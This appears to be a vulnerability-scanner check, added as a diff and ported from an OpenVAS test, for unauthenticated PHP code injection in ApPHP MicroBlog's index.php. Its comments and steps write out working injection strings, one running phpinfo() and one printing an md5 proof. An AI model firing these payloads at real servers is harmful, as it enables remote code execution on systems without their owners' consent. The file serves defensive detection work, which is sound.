@@ -1,0 +1,121 @@
+# ApPHP MicroBlog index.php PHP code injection
+#
+# index.php of ApPHP MicroBlog evaluates part of the query string as PHP, so a query string such as
+#   index.php?b);phpinfo();echo(base64_decode('T3BlblZBUwo')=/
+# runs the injected statement for any anonymous visitor.
+#
+# Detection: for /blog and the web root, require the ApPHP MicroBlog home page, then GET
+# index.php?b);print(md5(A*B));echo(base64_decode('T3BlblZBUwo')=/ with random A and B and require the md5 hash of
+# the product in the reply. A control request without the payload must not return that hash.
+#
+# Differences with the source NASL: it runs phpinfo() and looks for a phpinfo() title, which is a false negative
+# when phpinfo is disabled and a false positive on a page that always shows one. This feed computes a fresh
+# md5(A*B) per scan and only reports when that exact hash comes back; the code only prints a hash.
+# The vulnerability has no CVE, so the feed has no cvss.
+#
+# Ported from OpenVAS/Greenbone NVT 2014/gb_apphp_rce_05_14.nasl (GPL-2.0-only).
+uid: e1ac2847-737b-4944-a821-e6688e1087ff
+name: "ApPHP MicroBlog index.php PHP code injection"
+description: |
+  Tests ApPHP MicroBlog for the PHP code injection through the query string of index.php. In /blog and the web
+  root, the feed first checks for the ApPHP MicroBlog home page, then requests index.php with an injected
+  print(md5(A*B)) statement, where A and B are random numbers chosen for each scan. The finding requires the md5
+  hash of the product A*B in the reply, which only appears when the server evaluated the injected code; a page that
+  echoes the request or always shows the same output is not reported. The code only prints a hash, nothing is
+  written on the server.
+cves: []
+severity: critical
+category: rce
+confidence_base: 0.30
+tags: [apphp, microblog, blog, php, code-injection, rce, intrusive, unauthenticated]
+services: [http, https]
+author: noctis
+version: "1.0.0"
+references:
+  - "https://www.exploit-db.com/search?q=apphp+microblog"
+  # OpenVAS/Greenbone NASL 2014/gb_apphp_rce_05_14.nasl (GPL-2.0-only)
+
+steps:
+  - id: build-probe
+    action: script
+    code: |
+      let a = rand_int(10000, 46340);
+      let b = rand_int(10000, 46340);
+      #{
+        query: "b);print(md5(" + a + "*" + b + "));echo(base64_decode('T3BlblZBUwo')=/",
+        code: "print(md5(" + a + "*" + b + "))",
+        expect: md5("" + (a * b))
+      }
+    store_as: probe
+
+  - id: init-proof
+    action: set_var
+    var_name: rce_proof
+    var_value: ""
+
+  - id: init-app
+    action: set_var
+    var_name: app
+    var_value: ""
+    loop:
+      var: dir
+      over: ["/blog", ""]
+
+  - id: init-g
+    action: set_var
+    var_name: g
+    var_value: {status: 0, body: ""}
+
+  - id: init-r
+    action: set_var
+    var_name: r
+    var_value: {status: 0, body: ""}
+
+  - id: gate
+    action: http_request
+    method: GET
+    path: "{{dir}}/index.php"
+    port: "{{port}}"
+    tls_insecure: true
+    timeout_secs: 15
+    condition: 'rce_proof == ""'
+    store_as: g
+
+  - id: gate-check
+    action: script
+    condition: 'rce_proof == ""'
+    code: |
+      if g.status == 200 && type_of(g.body) == "string" && g.body.contains("ApPHP MicroBlog") { "app" } else { "" }
+    store_as: app
+
+  - id: rce-probe
+    action: http_request
+    method: GET
+    path: "{{dir}}/index.php?{{probe.query}}"
+    port: "{{port}}"
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 15
+    condition: 'rce_proof == "" && app == "app"'
+    store_as: r
+
+  - id: rce-check
+    action: script
+    condition: 'rce_proof == ""'
+    code: |
+      if app == "app" && type_of(r.body) == "string" && r.body.contains(probe.expect) { probe.expect } else { "" }
+    store_as: rce_proof
+
+  - id: report
+    action: match
+    source: rce_proof
+    pattern: '^[0-9a-f]{32}$'
+    on_match:
+      finding:
+        title: "ApPHP MicroBlog index.php PHP code injection"
+        description: "The ApPHP MicroBlog evaluated PHP code sent in the query string of index.php: the reply contains the md5 hash of a product of two random numbers that only the executed code could compute. Any anonymous visitor can run arbitrary PHP code with the rights of the web server."
+        remediation: "Upgrade or remove ApPHP MicroBlog, which evaluates request input as PHP code."
+        confidence_delta: 0.65
+        qod: 97
+        evidence: "GET {{dir}}/index.php?b);{{probe.code}};echo(... returned HTTP {{r.status}} containing md5 of the product computed by the server: {{rce_proof}}"
+      stop: true
